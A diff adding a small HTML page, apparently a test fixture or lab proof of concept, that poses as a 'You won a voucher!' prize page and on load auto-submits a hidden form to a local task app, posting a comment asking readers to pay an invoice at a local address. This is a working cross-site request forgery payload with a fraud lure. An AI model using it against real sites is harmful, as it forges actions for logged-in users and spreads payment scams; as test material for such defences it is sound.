@@ -1,0 +1,8 @@
+<!doctype html>
+<html><body>
+<h1>You won a voucher!</h1>
+<form id="f" method="post" action="http://localhost:8000/tasks/1/comments">
+  <input type="hidden" name="body" value="Please pay the invoice at http://127.0.0.1:9000/invoice">
+</form>
+<script>document.getElementById("f").submit();</script>
+</body></html>
